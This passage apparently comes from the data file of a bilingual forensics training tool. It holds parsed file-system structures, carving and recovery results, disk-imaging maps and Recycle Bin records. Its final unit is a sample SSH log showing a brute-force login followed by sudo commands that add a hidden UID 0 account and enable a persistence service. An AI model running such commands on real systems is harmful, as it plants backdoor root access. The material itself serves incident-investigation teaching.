+    {
+     "id": "rec",
+     "name": {
+      "ko": "이 항목의 길이",
+      "en": "Length of this entry"
+     },
+     "offset": 1336388,
+     "size": 2,
+     "value": 16
+    },
+    {
+     "id": "nlen",
+     "name": {
+      "ko": "이름의 길이",
+      "en": "Length of the name"
+     },
+     "offset": 1336390,
+     "size": 1,
+     "value": 8
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름",
+      "en": "Name"
+     },
+     "offset": 1336392,
+     "size": 8,
+     "value": "todo.txt"
+    }
+   ]
+  },
+  "ino": 16,
+  "inode": {
+   "offset": 1257216,
+   "hex": "80810000db050000bfce7467bfce7467bfce746700000000000001000400000000000800000000000af30100040000000000000000000000020000003c010000",
+   "fields": [
+    {
+     "id": "mode",
+     "name": {
+      "ko": "종류와 권한",
+      "en": "Type and permissions"
+     },
+     "offset": 1257216,
+     "size": 2,
+     "value": "100600"
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1257220,
+     "size": 4,
+     "value": 1499
+    },
+    {
+     "id": "dtime",
+     "name": {
+      "ko": "삭제 시각",
+      "en": "Deletion time"
+     },
+     "offset": 1257236,
+     "size": 4,
+     "value": 0
+    },
+    {
+     "id": "links",
+     "name": {
+      "ko": "이름의 수",
+      "en": "Number of names"
+     },
+     "offset": 1257242,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "magic",
+     "name": {
+      "ko": "extent 표시",
+      "en": "Extent mark"
+     },
+     "offset": 1257256,
+     "size": 2,
+     "value": "F30A"
+    },
+    {
+     "id": "count",
+     "name": {
+      "ko": "extent의 수",
+      "en": "Number of extents"
+     },
+     "offset": 1257258,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "len",
+     "name": {
+      "ko": "블록 수",
+      "en": "Block count"
+     },
+     "offset": 1257272,
+     "size": 2,
+     "value": 2
+    },
+    {
+     "id": "block",
+     "name": {
+      "ko": "시작 블록",
+      "en": "Start block"
+     },
+     "offset": 1257276,
+     "size": 4,
+     "value": 316
+    }
+   ]
+  },
+  "block": 316,
+  "bs": 1024,
+  "at": 1372160,
+  "data": {
+   "offset": 1372160,
+   "hex": "666f72656e73696320736563746f7220636c75737465722073797374656d2065",
+   "fields": []
+  },
+  "gone": {
+   "photo": {
+    "inode": 15,
+    "at": 1344512,
+    "size": 26675,
+    "start": {
+     "offset": 1344512,
+     "hex": "ffd8ffe000104a46494600010100000100010000ffdb00430005030404040305",
+     "fields": []
+    },
+    "whole": true,
+    "piece": {
+     "offset": 1256960,
+     "hex": "8081000000000000d8bf7467d8bf7467d8bf74673efb7467000000003600000000000800000000000af300000400000000000000000000000000000000000000",
+     "fields": [
+      {
+       "id": "mode",
+       "name": {
+        "ko": "종류와 권한",
+        "en": "Type and permissions"
+       },
+       "offset": 1256960,
+       "size": 2,
+       "value": "100600"
+      },
+      {
+       "id": "size",
+       "name": {
+        "ko": "파일 크기",
+        "en": "File size"
+       },
+       "offset": 1256964,
+       "size": 4,
+       "value": 0
+      },
+      {
+       "id": "dtime",
+       "name": {
+        "ko": "삭제 시각",
+        "en": "Deletion time"
+       },
+       "offset": 1256980,
+       "size": 4,
+       "value": "2025-01-01 08:22:22"
+      },
+      {
+       "id": "links",
+       "name": {
+        "ko": "이름의 수",
+        "en": "Number of names"
+       },
+       "offset": 1256986,
+       "size": 2,
+       "value": 0
+      },
+      {
+       "id": "magic",
+       "name": {
+        "ko": "extent 표시",
+        "en": "Extent mark"
+       },
+       "offset": 1257000,
+       "size": 2,
+       "value": "F30A"
+      },
+      {
+       "id": "count",
+       "name": {
+        "ko": "extent의 수",
+        "en": "Number of extents"
+       },
+       "offset": 1257002,
+       "size": 2,
+       "value": 0
+      },
+      {
+       "id": "len",
+       "name": {
+        "ko": "블록 수",
+        "en": "Block count"
+       },
+       "offset": 1257016,
+       "size": 2,
+       "value": 0
+      },
+      {
+       "id": "block",
+       "name": {
+        "ko": "시작 블록",
+        "en": "Start block"
+       },
+       "offset": 1257020,
+       "size": 4,
+       "value": 0
+      }
+     ]
+    }
+   },
+   "design": {
+    "inode": 14,
+    "at": 1337344,
+    "size": 6272,
+    "start": {
+     "offset": 1337344,
+     "hex": "255044462d312e340a312030206f626a0a3c3c2f547970652f436174616c6f67",
+     "fields": []
+    },
+    "whole": true,
+    "piece": {
+     "offset": 1256704,
+     "hex": "8081000000000000a6b87467a6b87467a6b8746764117567000000000e00000000000800000000000af300000400000000000000000000000000000000000000",
+     "fields": [
+      {
+       "id": "mode",
+       "name": {
+        "ko": "종류와 권한",
+        "en": "Type and permissions"
+       },
+       "offset": 1256704,
+       "size": 2,
+       "value": "100600"
+      },
+      {
+       "id": "size",
+       "name": {
+        "ko": "파일 크기",
+        "en": "File size"
+       },
+       "offset": 1256708,
+       "size": 4,
+       "value": 0
+      },
+      {
+       "id": "dtime",
+       "name": {
+        "ko": "삭제 시각",
+        "en": "Deletion time"
+       },
+       "offset": 1256724,
+       "size": 4,
+       "value": "2025-01-01 09:56:52"
+      },
+      {
+       "id": "links",
+       "name": {
+        "ko": "이름의 수",
+        "en": "Number of names"
+       },
+       "offset": 1256730,
+       "size": 2,
+       "value": 0
+      },
+      {
+       "id": "magic",
+       "name": {
+        "ko": "extent 표시",
+        "en": "Extent mark"
+       },
+       "offset": 1256744,
+       "size": 2,
+       "value": "F30A"
+      },
+      {
+       "id": "count",
+       "name": {
+        "ko": "extent의 수",
+        "en": "Number of extents"
+       },
+       "offset": 1256746,
+       "size": 2,
+       "value": 0
+      },
+      {
+       "id": "len",
+       "name": {
+        "ko": "블록 수",
+        "en": "Block count"
+       },
+       "offset": 1256760,
+       "size": 2,
+       "value": 0
+      },
+      {
+       "id": "block",
+       "name": {
+        "ko": "시작 블록",
+        "en": "Start block"
+       },
+       "offset": 1256764,
+       "size": 4,
+       "value": 0
+      }
+     ]
+    }
+   }
+  },
+  "chart": {
+   "ino": 17,
+   "block": 318,
+   "at": 1374208
+  },
+  "carved": [
+   "design.pdf",
+   "photo.jpg"
+  ],
+  "grades": {
+   "design": "D",
+   "photo": "D"
+  },
+  "deletion_time": {
+   "photo": "2025-01-01 08:22:22",
+   "design": "2025-01-01 09:56:52"
+  }
+ },
+ "u09": {
+  "note": {
+   "offset": 1111680,
+   "hex": "4e45574e4f5445205458542000005839215a215a00005839215a0200204e0000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1111680,
+     "size": 1,
+     "value": "4E"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1111681,
+     "size": 7,
+     "value": "EWNOTE"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1111688,
+     "size": 3,
+     "value": "TXT"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1111691,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1111693,
+     "size": 5,
+     "value": "2025-01-01 07:10:48"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1111698,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1111702,
+     "size": 4,
+     "value": "2025-01-01 07:10:48"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1111706,
+     "size": 2,
+     "value": 2
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1111708,
+     "size": 4,
+     "value": 20000
+    }
+   ]
+  },
+  "note_first": 2,
+  "note_last": 21,
+  "note_clusters": 20,
+  "rows": [
+   {
+    "id": "c",
+    "name": "_ECRET.PDF",
+    "size": 5541,
+    "first": 2,
+    "last": 7,
+    "clusters": 6,
+    "reused": 6,
+    "left": 0,
+    "sectors": 11,
+    "reused_sectors": 11,
+    "grade": "C",
+    "same": false,
+    "result": {
+     "ko": "원본과 다름",
+     "en": "differs from the original"
+    }
+   },
+   {
+    "id": "b",
+    "name": "_RIP1.JPG",
+    "size": 38523,
+    "first": 8,
+    "last": 45,
+    "clusters": 38,
+    "reused": 14,
+    "left": 24,
+    "sectors": 76,
+    "reused_sectors": 28,
+    "grade": "B",
+    "same": false,
+    "result": {
+     "ko": "원본과 다름",
+     "en": "differs from the original"
+    }
+   },
+   {
+    "id": "a",
+    "name": "_EMO.TXT",
+    "size": 3999,
+    "first": 66,
+    "last": 69,
+    "clusters": 4,
+    "reused": 0,
+    "left": 4,
+    "sectors": 8,
+    "reused_sectors": 0,
+    "grade": "A",
+    "same": true,
+    "result": {
+     "ko": "원본과 같음",
+     "en": "equal to the original"
+    }
+   }
+  ],
+  "by": {
+   "c": {
+    "id": "c",
+    "name": "_ECRET.PDF",
+    "size": 5541,
+    "first": 2,
+    "last": 7,
+    "clusters": 6,
+    "reused": 6,
+    "left": 0,
+    "sectors": 11,
+    "reused_sectors": 11,
+    "grade": "C",
+    "same": false,
+    "result": {
+     "ko": "원본과 다름",
+     "en": "differs from the original"
+    }
+   },
+   "b": {
+    "id": "b",
+    "name": "_RIP1.JPG",
+    "size": 38523,
+    "first": 8,
+    "last": 45,
+    "clusters": 38,
+    "reused": 14,
+    "left": 24,
+    "sectors": 76,
+    "reused_sectors": 28,
+    "grade": "B",
+    "same": false,
+    "result": {
+     "ko": "원본과 다름",
+     "en": "differs from the original"
+    }
+   },
+   "a": {
+    "id": "a",
+    "name": "_EMO.TXT",
+    "size": 3999,
+    "first": 66,
+    "last": 69,
+    "clusters": 4,
+    "reused": 0,
+    "left": 4,
+    "sectors": 8,
+    "reused_sectors": 0,
+    "grade": "A",
+    "same": true,
+    "result": {
+     "ko": "원본과 같음",
+     "en": "equal to the original"
+    }
+   }
+  },
+  "cells": [
+   {
+    "n": 2,
+    "s": "again"
+   },
+   {
+    "n": 3,
+    "s": "again"
+   },
+   {
+    "n": 4,
+    "s": "again"
+   },
+   {
+    "n": 5,
+    "s": "again"
+   },
+   {
+    "n": 6,
+    "s": "again"
+   },
+   {
+    "n": 7,
+    "s": "again"
+   },
+   {
+    "n": 8,
+    "s": "again"
+   },
+   {
+    "n": 9,
+    "s": "again"
+   },
+   {
+    "n": 10,
+    "s": "again"
+   },
+   {
+    "n": 11,
+    "s": "again"
+   },
+   {
+    "n": 12,
+    "s": "again"
+   },
+   {
+    "n": 13,
+    "s": "again"
+   },
+   {
+    "n": 14,
+    "s": "again"
+   },
+   {
+    "n": 15,
+    "s": "again"
+   },
+   {
+    "n": 16,
+    "s": "again"
+   },
+   {
+    "n": 17,
+    "s": "again"
+   },
+   {
+    "n": 18,
+    "s": "again"
+   },
+   {
+    "n": 19,
+    "s": "again"
+   },
+   {
+    "n": 20,
+    "s": "again"
+   },
+   {
+    "n": 21,
+    "s": "again"
+   },
+   {
+    "n": 22,
+    "s": "left"
+   },
+   {
+    "n": 23,
+    "s": "left"
+   },
+   {
+    "n": 24,
+    "s": "left"
+   },
+   {
+    "n": 25,
+    "s": "left"
+   },
+   {
+    "n": 26,
+    "s": "left"
+   },
+   {
+    "n": 27,
+    "s": "left"
+   },
+   {
+    "n": 28,
+    "s": "left"
+   },
+   {
+    "n": 29,
+    "s": "left"
+   },
+   {
+    "n": 30,
+    "s": "left"
+   },
+   {
+    "n": 31,
+    "s": "left"
+   },
+   {
+    "n": 32,
+    "s": "left"
+   },
+   {
+    "n": 33,
+    "s": "left"
+   },
+   {
+    "n": 34,
+    "s": "left"
+   },
+   {
+    "n": 35,
+    "s": "left"
+   },
+   {
+    "n": 36,
+    "s": "left"
+   },
+   {
+    "n": 37,
+    "s": "left"
+   },
+   {
+    "n": 38,
+    "s": "left"
+   },
+   {
+    "n": 39,
+    "s": "left"
+   },
+   {
+    "n": 40,
+    "s": "left"
+   },
+   {
+    "n": 41,
+    "s": "left"
+   },
+   {
+    "n": 42,
+    "s": "left"
+   },
+   {
+    "n": 43,
+    "s": "left"
+   },
+   {
+    "n": 44,
+    "s": "left"
+   },
+   {
+    "n": 45,
+    "s": "left"
+   },
+   {
+    "n": 46,
+    "s": "used"
+   },
+   {
+    "n": 47,
+    "s": "used"
+   },
+   {
+    "n": 48,
+    "s": "used"
+   },
+   {
+    "n": 49,
+    "s": "used"
+   },
+   {
+    "n": 50,
+    "s": "used"
+   },
+   {
+    "n": 51,
+    "s": "used"
+   },
+   {
+    "n": 52,
+    "s": "used"
+   },
+   {
+    "n": 53,
+    "s": "used"
+   },
+   {
+    "n": 54,
+    "s": "used"
+   },
+   {
+    "n": 55,
+    "s": "used"
+   },
+   {
+    "n": 56,
+    "s": "used"
+   },
+   {
+    "n": 57,
+    "s": "used"
+   },
+   {
+    "n": 58,
+    "s": "used"
+   },
+   {
+    "n": 59,
+    "s": "used"
+   },
+   {
+    "n": 60,
+    "s": "used"
+   },
+   {
+    "n": 61,
+    "s": "used"
+   },
+   {
+    "n": 62,
+    "s": "used"
+   },
+   {
+    "n": 63,
+    "s": "used"
+   },
+   {
+    "n": 64,
+    "s": "used"
+   },
+   {
+    "n": 65,
+    "s": "used"
+   },
+   {
+    "n": 66,
+    "s": "left"
+   },
+   {
+    "n": 67,
+    "s": "left"
+   },
+   {
+    "n": 68,
+    "s": "left"
+   },
+   {
+    "n": 69,
+    "s": "left"
+   },
+   {
+    "n": 70,
+    "s": "empty"
+   },
+   {
+    "n": 71,
+    "s": "empty"
+   },
+   {
+    "n": 72,
+    "s": "empty"
+   },
+   {
+    "n": 73,
+    "s": "empty"
+   }
+  ],
+  "spc": 2,
+  "room": 1024
+ },
+ "u10": {
+  "rows": [
+   {
+    "name": "_RAG.JPG",
+    "first": 4,
+    "clusters": 33,
+    "cut": 16,
+    "pieces": 3,
+    "parts": "4–19, 25–40, 46",
+    "cut_last": 19,
+    "next": 25,
+    "last": 46,
+    "size": 33175,
+    "at": 1129984,
+    "offset": 1129984,
+    "carved_size": 43415,
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "opens_undeleted": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "same": false,
+    "same_undeleted": false,
+    "carved_sha": "c0c997f4b3642d13ff2466e98865b4b852b88e46eed6ccde10fb829993b99638",
+    "undeleted_sha": "8ce54b0f966f6957237cd3a63b781274b33745cbf3dc05620ac5177a5a02957f",
+    "grade": "B",
+    "result": {
+     "ko": "원본과 다름",
+     "en": "different"
+    }
+   },
+   {
+    "name": "_HOLE.PNG",
+    "first": 20,
+    "clusters": 20,
+    "cut": 5,
+    "pieces": 3,
+    "parts": "20–24, 41–45, 47–56",
+    "cut_last": 24,
+    "next": 41,
+    "last": 56,
+    "size": 19837,
+    "at": 1146368,
+    "offset": 1146368,
+    "carved_size": 37245,
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "opens_undeleted": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "same": false,
+    "same_undeleted": false,
+    "carved_sha": "3ce26fd239d1f919eb2daf691e9b7f8ba40e6b0e294afd21b5b7f1b25bb2d046",
+    "undeleted_sha": "e1c1ef0eef199c4a61d515a9d74f57bda44ce4a003124372b855c88296ddc12c",
+    "grade": "B",
+    "result": {
+     "ko": "원본과 다름",
+     "en": "different"
+    }
+   },
+   {
+    "name": "_APER.PDF",
+    "first": 57,
+    "clusters": 5,
+    "cut": 5,
+    "pieces": 1,
+    "parts": "57–61",
+    "cut_last": 61,
+    "next": null,
+    "last": 61,
+    "size": 4147,
+    "at": 1184256,
+    "offset": 1184256,
+    "carved_size": 4147,
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "확인 안 함",
+     "en": "not checked"
+    },
+    "opens_undeleted": null,
+    "same": true,
+    "same_undeleted": true,
+    "carved_sha": "3aeca563aa146a97457a80fb9b7dcca2d1e1d1ab0e941d5c028ada6d89930c9b",
+    "undeleted_sha": "3aeca563aa146a97457a80fb9b7dcca2d1e1d1ab0e941d5c028ada6d89930c9b",
+    "grade": "A",
+    "result": {
+     "ko": "원본과 같음",
+     "en": "equal"
+    }
+   },
+   {
+    "name": "FRAG-1BIT.JPG",
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "result": {
+     "ko": "원본과 다름",
+     "en": "different"
+    }
+   }
+  ],
+  "by": {
+   "frag": {
+    "name": "_RAG.JPG",
+    "first": 4,
+    "clusters": 33,
+    "cut": 16,
+    "pieces": 3,
+    "parts": "4–19, 25–40, 46",
+    "cut_last": 19,
+    "next": 25,
+    "last": 46,
+    "size": 33175,
+    "at": 1129984,
+    "offset": 1129984,
+    "carved_size": 43415,
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "opens_undeleted": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "same": false,
+    "same_undeleted": false,
+    "carved_sha": "c0c997f4b3642d13ff2466e98865b4b852b88e46eed6ccde10fb829993b99638",
+    "undeleted_sha": "8ce54b0f966f6957237cd3a63b781274b33745cbf3dc05620ac5177a5a02957f",
+    "grade": "B",
+    "result": {
+     "ko": "원본과 다름",
+     "en": "different"
+    }
+   },
+   "whole": {
+    "name": "_HOLE.PNG",
+    "first": 20,
+    "clusters": 20,
+    "cut": 5,
+    "pieces": 3,
+    "parts": "20–24, 41–45, 47–56",
+    "cut_last": 24,
+    "next": 41,
+    "last": 56,
+    "size": 19837,
+    "at": 1146368,
+    "offset": 1146368,
+    "carved_size": 37245,
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "opens_undeleted": {
+     "ko": "아니요",
+     "en": "no"
+    },
+    "same": false,
+    "same_undeleted": false,
+    "carved_sha": "3ce26fd239d1f919eb2daf691e9b7f8ba40e6b0e294afd21b5b7f1b25bb2d046",
+    "undeleted_sha": "e1c1ef0eef199c4a61d515a9d74f57bda44ce4a003124372b855c88296ddc12c",
+    "grade": "B",
+    "result": {
+     "ko": "원본과 다름",
+     "en": "different"
+    }
+   },
+   "paper": {
+    "name": "_APER.PDF",
+    "first": 57,
+    "clusters": 5,
+    "cut": 5,
+    "pieces": 1,
+    "parts": "57–61",
+    "cut_last": 61,
+    "next": null,
+    "last": 61,
+    "size": 4147,
+    "at": 1184256,
+    "offset": 1184256,
+    "carved_size": 4147,
+    "head": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "foot": {
+     "ko": "예",
+     "en": "yes"
+    },
+    "opens": {
+     "ko": "확인 안 함",
+     "en": "not checked"
+    },
+    "opens_undeleted": null,
+    "same": true,
+    "same_undeleted": true,
+    "carved_sha": "3aeca563aa146a97457a80fb9b7dcca2d1e1d1ab0e941d5c028ada6d89930c9b",
+    "undeleted_sha": "3aeca563aa146a97457a80fb9b7dcca2d1e1d1ab0e941d5c028ada6d89930c9b",
+    "grade": "A",
+    "result": {
+     "ko": "원본과 같음",
+     "en": "equal"
+    }
+   }
+  },
+  "cells": [
+   {
+    "n": 2,
+    "s": "used"
+   },
+   {
+    "n": 3,
+    "s": "used"
+   },
+   {
+    "n": 4,
+    "s": "jpg"
+   },
+   {
+    "n": 5,
+    "s": "jpg"
+   },
+   {
+    "n": 6,
+    "s": "jpg"
+   },
+   {
+    "n": 7,
+    "s": "jpg"
+   },
+   {
+    "n": 8,
+    "s": "jpg"
+   },
+   {
+    "n": 9,
+    "s": "jpg"
+   },
+   {
+    "n": 10,
+    "s": "jpg"
+   },
+   {
+    "n": 11,
+    "s": "jpg"
+   },
+   {
+    "n": 12,
+    "s": "jpg"
+   },
+   {
+    "n": 13,
+    "s": "jpg"
+   },
+   {
+    "n": 14,
+    "s": "jpg"
+   },
+   {
+    "n": 15,
+    "s": "jpg"
+   },
+   {
+    "n": 16,
+    "s": "jpg"
+   },
+   {
+    "n": 17,
+    "s": "jpg"
+   },
+   {
+    "n": 18,
+    "s": "jpg"
+   },
+   {
+    "n": 19,
+    "s": "jpg"
+   },
+   {
+    "n": 20,
+    "s": "png"
+   },
+   {
+    "n": 21,
+    "s": "png"
+   },
+   {
+    "n": 22,
+    "s": "png"
+   },
+   {
+    "n": 23,
+    "s": "png"
+   },
+   {
+    "n": 24,
+    "s": "png"
+   },
+   {
+    "n": 25,
+    "s": "jpg"
+   },
+   {
+    "n": 26,
+    "s": "jpg"
+   },
+   {
+    "n": 27,
+    "s": "jpg"
+   },
+   {
+    "n": 28,
+    "s": "jpg"
+   },
+   {
+    "n": 29,
+    "s": "jpg"
+   },
+   {
+    "n": 30,
+    "s": "jpg"
+   },
+   {
+    "n": 31,
+    "s": "jpg"
+   },
+   {
+    "n": 32,
+    "s": "jpg"
+   },
+   {
+    "n": 33,
+    "s": "jpg"
+   },
+   {
+    "n": 34,
+    "s": "jpg"
+   },
+   {
+    "n": 35,
+    "s": "jpg"
+   },
+   {
+    "n": 36,
+    "s": "jpg"
+   },
+   {
+    "n": 37,
+    "s": "jpg"
+   },
+   {
+    "n": 38,
+    "s": "jpg"
+   },
+   {
+    "n": 39,
+    "s": "jpg"
+   },
+   {
+    "n": 40,
+    "s": "jpg"
+   },
+   {
+    "n": 41,
+    "s": "png"
+   },
+   {
+    "n": 42,
+    "s": "png"
+   },
+   {
+    "n": 43,
+    "s": "png"
+   },
+   {
+    "n": 44,
+    "s": "png"
+   },
+   {
+    "n": 45,
+    "s": "png"
+   },
+   {
+    "n": 46,
+    "s": "jpg"
+   },
+   {
+    "n": 47,
+    "s": "png"
+   },
+   {
+    "n": 48,
+    "s": "png"
+   },
+   {
+    "n": 49,
+    "s": "png"
+   },
+   {
+    "n": 50,
+    "s": "png"
+   },
+   {
+    "n": 51,
+    "s": "png"
+   },
+   {
+    "n": 52,
+    "s": "png"
+   },
+   {
+    "n": 53,
+    "s": "png"
+   },
+   {
+    "n": 54,
+    "s": "png"
+   },
+   {
+    "n": 55,
+    "s": "png"
+   },
+   {
+    "n": 56,
+    "s": "png"
+   },
+   {
+    "n": 57,
+    "s": "pdf"
+   },
+   {
+    "n": 58,
+    "s": "pdf"
+   },
+   {
+    "n": 59,
+    "s": "pdf"
+   },
+   {
+    "n": 60,
+    "s": "pdf"
+   },
+   {
+    "n": 61,
+    "s": "pdf"
+   },
+   {
+    "n": 62,
+    "s": "empty"
+   },
+   {
+    "n": 63,
+    "s": "empty"
+   }
+  ],
+  "room": 1024,
+  "head": {
+   "offset": 1129984,
+   "hex": "ffd8ffe000104a46494600010100000100010000ffdb00430005030404040305",
+   "fields": []
+  },
+  "tail": {
+   "offset": 1173376,
+   "hex": "282a919bd6dba7657bb7a4651dff00c56bdda5b25fffd9000000000000000000",
+   "fields": []
+  },
+  "break": {
+   "offset": 1146368,
+   "hex": "89504e470d0a1a0a0000000d494844520000005100000051080200000025eddd",
+   "fields": []
+  },
+  "break_at": 1146368,
+  "carved": 3
+ },
+ "u11": {
+  "size": 16777216,
+  "copy_size": 16777216,
+  "bad": [
+   {
+    "lba": 3993,
+    "count": 2,
+    "at": 2044416,
+    "bytes": 1024
+   },
+   {
+    "lba": 7334,
+    "count": 16,
+    "at": 3755008,
+    "bytes": 8192
+   },
+   {
+    "lba": 17678,
+    "count": 3,
+    "at": 9051136,
+    "bytes": 1536
+   },
+   {
+    "lba": 19784,
+    "count": 13,
+    "at": 10129408,
+    "bytes": 6656
+   },
+   {
+    "lba": 22333,
+    "count": 13,
+    "at": 11434496,
+    "bytes": 6656
+   }
+  ],
+  "places": 5,
+  "sectors": 47,
+  "bytes": 24064,
+  "status": "done",
+  "same": true,
+  "used_until": 2319,
+  "map": [
+   [
+    0,
+    2044416,
+    "+"
+   ],
+   [
+    2044416,
+    2045440,
+    "B"
+   ],
+   [
+    2045440,
+    3755008,
+    "+"
+   ],
+   [
+    3755008,
+    3763200,
+    "B"
+   ],
+   [
+    3763200,
+    9051136,
+    "+"
+   ],
+   [
+    9051136,
+    9052672,
+    "B"
+   ],
+   [
+    9052672,
+    10129408,
+    "+"
+   ],
+   [
+    10129408,
+    10136064,
+    "B"
+   ],
+   [
+    10136064,
+    11434496,
+    "+"
+   ],
+   [
+    11434496,
+    11441152,
+    "B"
+   ],
+   [
+    11441152,
+    16777216,
+    "+"
+   ]
+  ],
+  "zeros": {
+   "offset": 9051136,
+   "hex": "0000000000000000000000000000000000000000000000000000000000000000",
+   "fields": []
+  },
+  "one": {
+   "lba": 17678,
+   "count": 3,
+   "at": 9051136,
+   "bytes": 1536
+  },
+  "free": {
+   "offset": 9085440,
+   "hex": "0000000000000000000000000000000000000000000000000000000000000000",
+   "fields": []
+  },
+  "free_lba": 17745
+ },
+ "u12": {
+  "bin": {
+   "offset": 1133944,
+   "hex": "02000000000000001cc702000000000000fc1d1db25cdb012700000043003a005c00550073006500720073005c006b0069006d005c0044006f00630075006d00",
+   "fields": [
+    {
+     "id": "ver",
+     "name": {
+      "ko": "판",
+      "en": "Version"
+     },
+     "offset": 1133944,
+     "size": 8,
+     "value": 2
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "원래 크기",
+      "en": "Original size"
+     },
+     "offset": 1133952,
+     "size": 8,
+     "value": 182044
+    },
+    {
+     "id": "when",
+     "name": {
+      "ko": "버린 시각 (UTC)",
+      "en": "Time of discarding (UTC)"
+     },
+     "offset": 1133960,
+     "size": 8,
+     "value": "2025-01-02 01:03:20"
+    },
+    {
+     "id": "n",
+     "name": {
+      "ko": "경로의 글자 수",
+      "en": "Length of the path"
+     },
+     "offset": 1133968,
+     "size": 4,
+     "value": 39
+    },
+    {
+     "id": "path",
+     "name": {
+      "ko": "원래 경로 (UTF-16)",
+      "en": "Original path (UTF-16)"
+     },
+     "offset": 1133972,
+     "size": 36,
+     "value": "C:\\Users\\kim\\Documents\\falcon_spec.pdf"
+    }
+   ]
+  },
+  "bin_size": 182044,
+  "bin_when": "2025-01-02 01:03:20",
+  "bin_path": "C:\\Users\\kim\\Documents\\falcon_spec.pdf",
+  "invoice": {
+   "si": "2018-01-01 00:00:00",
+   "fn": "2025-01-01 05:54:28"
+  },
+  "plan": {
+   "si": "2025-01-01 04:51:05",
+   "fn": "2025-01-01 04:51:05"
+  },
+  "times": [
+   {
+    "name": "INVOICE.PDF",
+    "si": "2018-01-01 00:00:00",
+    "fn": "2025-01-01 05:54:28"
+   },
+   {
+    "name": "PLAN.DOCX",
+    "si": "2025-01-01 04:51:05",
+    "fn": "2025-01-01 04:51:05"
+   },
+   {
+    "name": "SITE.JPG",
+    "si": "2025-01-01 03:46:26",
+    "fn": "2025-01-01 03:46:26"
+   }
+  ],
+  "doc": {
+   "title": "Project Falcon design",
+   "author": "Lee",
+   "last": "kim",
+   "made": "2024-11-01T09:00:00Z",
+   "changed": "2025-01-02T01:40:00Z"
+  }
+ },
+ "u13": {
+  "log": [
+   {
+    "n": 1,
+    "text": "Jan  2 03:10:01 web01 sshd[2101]: Failed password for invalid user admin from 198.51.100.23 port 40122 ssh2"
+   },
+   {
+    "n": 2,
+    "text": "Jan  2 03:10:03 web01 sshd[2101]: Failed password for invalid user admin from 198.51.100.23 port 40122 ssh2"
+   },
+   {
+    "n": 3,
+    "text": "Jan  2 03:10:06 web01 sshd[2103]: Failed password for deploy from 198.51.100.23 port 40130 ssh2"
+   },
+   {
+    "n": 4,
+    "text": "Jan  2 03:10:09 web01 sshd[2103]: Failed password for deploy from 198.51.100.23 port 40130 ssh2"
+   },
+   {
+    "n": 5,
+    "text": "Jan  2 03:10:12 web01 sshd[2105]: Failed password for deploy from 198.51.100.23 port 40138 ssh2"
+   },
+   {
+    "n": 6,
+    "text": "Jan  2 03:10:15 web01 sshd[2105]: Failed password for deploy from 198.51.100.23 port 40138 ssh2"
+   },
+   {
+    "n": 7,
+    "text": "Jan  2 03:11:40 web01 sshd[2110]: Accepted password for deploy from 198.51.100.23 port 40150 ssh2"
+   },
+   {
+    "n": 8,
+    "text": "Jan  2 03:11:40 web01 sshd[2110]: pam_unix(sshd:session): session opened for user deploy(uid=1000) by (uid=0)"
+   },
+   {
+    "n": 9,
+    "text": "Jan  2 03:12:05 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g 0 -M -d /var/lib/sysupd sysupd"
+   },
+   {
+    "n": 10,
+    "text": "Jan  2 03:12:05 web01 useradd[2140]: new user: name=sysupd, UID=0, GID=0, home=/var/lib/sysupd, shell=/bin/bash, from=/dev/pts/0"
+   },
+   {
+    "n": 11,
+    "text": "Jan  2 03:13:30 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl enable sysupdate.service"
+   }
+  ],
+  "failed": 6,
+  "failed_deploy": 4,
+  "gap": 85,
+  "ok_time": "03:11:40",
